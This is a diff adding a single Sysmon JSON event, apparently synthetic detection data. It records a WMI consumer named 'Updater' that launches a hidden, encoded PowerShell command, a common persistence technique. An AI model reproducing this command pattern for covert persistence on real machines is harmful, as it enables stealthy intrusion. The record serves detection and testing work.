@@ -1,0 +1,18 @@
+{
+  "sensor": "sysmon",
+  "channel": "Microsoft-Windows-Sysmon/Operational",
+  "event_id": 20,
+  "record_id": 48304,
+  "ts": "2026-11-09T01:23:01.1000000Z",
+  "user": {
+    "name": "runneradmin",
+    "domain": "WIN-TAWNY01"
+  },
+  "wmi": {
+    "kind": "WmiConsumerEvent",
+    "operation": "Created",
+    "name": "Updater",
+    "type": "Command Line",
+    "destination": "powershell.exe -nop -w hidden -enc SQBFAFgA"
+  }
+}
